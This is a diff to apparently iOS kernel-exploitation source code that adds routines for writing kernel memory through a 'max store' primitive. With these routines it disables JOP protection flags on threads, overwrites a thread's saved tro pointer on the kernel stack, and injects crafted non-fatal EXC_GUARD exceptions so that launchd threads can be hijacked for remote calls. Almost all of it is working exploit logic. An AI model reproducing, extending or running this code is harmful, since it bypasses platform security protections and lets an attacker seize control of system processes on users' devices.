@@ -32,6 +32,7 @@
 #import "../kexploit/kexploit_opa334.h"
 #import "../kexploit/ksafe.h"
 #import "../kexploit/terminus_bridge.h"
+#import "../terminus/sources/krw/terminus_krw.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/offsets.h"
 #import "../kexploit/kutils.h"
@@ -1099,8 +1100,27 @@ static bool rc_disable_user_jop(uint64_t thread)
         g_RC_jopSaves[slot].pid = (uint32_t)g_RC_targetPid;
         g_RC_jopSaves[slot].used = 1;
     }
-    printf("[RC] jop: thread=%#llx flags_q=%#llx flags=%#x\n", thread, q, (uint32_t)q);
+    printf("[RC] jop: thread=%#llx flags_q=%#llx flags=%#x pad=%#x\n",
+           thread, q, (uint32_t)q, (uint32_t)(q >> 32));
     if (q & 1ULL) return true;
+    if (terminus_backend_active()) {
+        // Terminus H12 carrier: the max store rejects a value whose high 32-bit
+        // lane is zero (the 0x17 flags value left the thread unchanged). The
+        // high lane here is the 4-byte padding before machine.contextData, never
+        // read — set it to 1 and take the monotonic max store (no transient zero).
+        uint64_t desired = (1ULL << 32) | (q | 1ULL);
+        int r = krw_kmax64(thread + jopFlagsOff, desired);
+        uint64_t q2 = 0;
+        bool ok = (r == 0) && thread_read64_checked(thread + jopFlagsOff, &q2) &&
+                  (q2 & 1ULL) != 0;
+        if (!ok) {
+            // kmax unavailable (socket carrier active) — fall back to the exact store.
+            ok = thread_write64_checked(thread + jopFlagsOff, q | 1ULL) &&
+                 thread_read64_checked(thread + jopFlagsOff, &q2) && (q2 & 1ULL);
+        }
+        printf("[RC] jop: kmax r=%d flags_after=%#llx ok=%d\n", r, q2, ok ? 1 : 0);
+        return ok;
+    }
     if (!thread_write64_checked(thread + jopFlagsOff, q | 1ULL)) {
         printf("[RC] jop: write failed thread=%#llx\n", thread);
         return false;
@@ -1150,7 +1170,10 @@ static int rc_disable_user_jop_restore_all(const char *where)
             continue;
         }
         n++;
-        if (thread_write64_checked(t + RC_THREAD_MACHINE_FLAGS_OFF, orig)) {
+        uint64_t back = orig;
+        if (terminus_backend_active() && (back >> 32) == 0)
+            back |= (1ULL << 32);   // carrier high-lane requirement (padding only)
+        if (thread_write64_checked(t + RC_THREAD_MACHINE_FLAGS_OFF, back)) {
             g_RC_jopSaves[i].used = 0;
             okn++;
         } else {
@@ -1878,6 +1901,40 @@ static void reap_dead_port_names_if_needed(const char *reason)
 // (b) never overlaps another of our threads inside the trap family. A refusal
 // is a clean init/arming failure; every caller unwinds on false.
 static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass);
+// Terminus demo rc_patch_slot: the blocked helper's spilled x27 (tro) slot is
+// patched through the max carrier when the target tro is numerically greater
+// (monotonic, no transient zero of the slot), else the exact store with the
+// needle restored on failure. A kmax of (dummyTro - 1) proves the stack
+// address is accepted without changing the slot.
+static bool rc_write_tro_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro)
+{
+    if (!terminus_backend_active()) {
+        kwrite64(slot, targetTro);
+        return true;
+    }
+    int c = krw_kmax64(slot, dummyTro - 1);
+    if (c == 0 && targetTro > dummyTro) {
+        int r = krw_kmax64(slot, targetTro);
+        if (r == 0) return true;
+        printf("[RC] tro-slot max failed slot=%#llx target=%#llx r=%d — trying exact\n",
+               slot, targetTro, r);
+    } else if (c == 0) {
+        // canary ok, target not monotonic — exact store below
+    } else {
+        // canary failed: address refused OR kmax unavailable (socket carrier)
+        printf("[RC] tro-slot canary r=%d slot=%#llx — trying exact store\n", c, slot);
+    }
+    int r = krw_kwrite64_exact(slot, targetTro);
+    if (r != 0) {
+        // Put the needle back so a released thread never resumes with a null tro.
+        if (krw_kmax64(slot, dummyTro) != 0)
+            (void)krw_kwrite64_exact(slot, dummyTro);
+        printf("[RC] tro-slot exact failed slot=%#llx target=%#llx r=%d — needle restored\n",
+               slot, targetTro, r);
+        return false;
+    }
+    return true;
+}
 // iOS 27 teardown: allow the exception-action clear TRO swap to proceed even
 // when the stop/gate flags are set (destroy may run while the gate is blocked).
 static __thread int t_rc_troswap_teardown = 0;
@@ -2247,7 +2304,13 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                            __FUNCTION__, __LINE__, tro);
                     continue;
                 }
-                kwrite64(trunc_page(kernelSP) + found, tro);
+                if (!rc_write_tro_slot(trunc_page(kernelSP) + found,
+                                       g_RC_dummyThreadTro, tro)) {
+                    printf("[RC] arm: tro-slot carrier write failed slot=%#llx "
+                           "target=%#llx — continuing to poll\n",
+                           trunc_page(kernelSP) + found, tro);
+                    continue;
+                }
                 success = true;
                 break;
             } else {
@@ -2491,19 +2554,21 @@ static bool rc_pc_is_sentinel(uint64_t pc)
 }
 
 // Round 19: the exact guard code this session injects (see init: GUARD_TYPE_
-// MACH_PORT / kGUARD_EXC_INVALID_RIGHT / target 0xf503 — the 0xf503 marker is
-// an arbitrary pe_main.js constant no real guard violation carries). The
-// kernel delivers our written guard_exc_info_code verbatim as the message's
-// codeFirst, so a received EXC_GUARD is PROVABLY ours iff it matches. This is
-// the responder's ownership gate: it must never mass-answer traps we did not
-// arm (a real launchd guard violation or another thread's crash answered with
-// its own state resumes the thread into the same fault — the 19:58:34 storm).
+// MACH_PORT / non-fatal flavor / target 0x4141. Terminus demo: a guard code
+// above MAX_OPTIONAL_kGUARD_EXC_CODE (0x00100000) is never fatal even when
+// task_exc_guard has MP_FATAL set, and the unique 0x4141 target marks the
+// message as ours. The kernel delivers our written guard_exc_info_code
+// verbatim as the message's codeFirst, so a received EXC_GUARD is PROVABLY
+// ours iff it matches. This is the responder's ownership gate: it must never
+// mass-answer traps we did not arm.
+#define RC_GUARD_EXC_NON_FATAL   0x00100000ULL
+#define RC_GUARD_TARGET_MARKER   0x4141ULL
 static uint64_t rc_injected_guard_code(void)
 {
     uint64_t code = 0;
     EXC_GUARD_ENCODE_TYPE(code, GUARD_TYPE_MACH_PORT);
-    EXC_GUARD_ENCODE_FLAVOR(code, kGUARD_EXC_INVALID_RIGHT);
-    EXC_GUARD_ENCODE_TARGET(code, 0xf503ULL);
+    EXC_GUARD_ENCODE_FLAVOR(code, RC_GUARD_EXC_NON_FATAL);
+    EXC_GUARD_ENCODE_TARGET(code, RC_GUARD_TARGET_MARKER);
     return code;
 }
 
@@ -2515,7 +2580,7 @@ static bool rc_exc_is_own_guard(const ExceptionMessage *e)
     // variant rewrites the flavor bits on delivery.
     return e->codeFirst == want ||
            ((e->codeFirst >> 61) == GUARD_TYPE_MACH_PORT &&
-            (e->codeFirst & 0xffffffffULL) == 0xf503ULL);
+            (e->codeFirst & 0xffffffffULL) == RC_GUARD_TARGET_MARKER);
 }
 
 // Round 18: generalized crash re-park. Never reply a crash message with its
@@ -5393,10 +5458,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         return -1;
     }
 
-    mach_exception_code_t guardCode = 0;
-    EXC_GUARD_ENCODE_TYPE(guardCode, GUARD_TYPE_MACH_PORT);
-    EXC_GUARD_ENCODE_FLAVOR(guardCode, kGUARD_EXC_INVALID_RIGHT);
-    EXC_GUARD_ENCODE_TARGET(guardCode, 0xf503ULL);  // ??? what is 0xf503 value meaning?
+    mach_exception_code_t guardCode = (mach_exception_code_t)rc_injected_guard_code();
 
     uint64_t firstPortAddr = task_get_ipc_port_kobject(selfTask, firstExceptionPort);
     uint64_t secondPortAddr = task_get_ipc_port_kobject(selfTask, secondExceptionPort);
@@ -5507,6 +5569,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // (Round 41: this is now the DEFAULT; the fastkill launchd sessions cap
     // themselves via remote_call_set_next_init_target_threads — 4 since
     // round 46, 2 before.)
+    int armAttempt = 1;
     int targetInjectedThreadCount = (armAttempt == 1)
         ? RC_DEFAULT_TARGET_INJECTED_THREADS
         : RC_FALLBACK_TARGET_INJECTED_THREADS;
@@ -5598,7 +5661,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // first; the injected guard AST + cpu pending_ast then traps immediately
     // instead of waiting for an idle launchd thread to hit a guarded port.
     uint64_t preferredThread = rc_pick_preferred_target_thread(g_RC_taskAddr, NULL);
-    for (int armAttempt = 1; armAttempt <= kMaxArmAttempts && !gotFirstTrap; armAttempt++) {
+    for (armAttempt = 1; armAttempt <= kMaxArmAttempts && !gotFirstTrap; armAttempt++) {
         rc_liveness_cache_clear();   // one liveness check per arm attempt
         // Round 24: the gate can close between entry and any attempt (a lock /
         // background lands mid-init). Arming is refused deterministically in
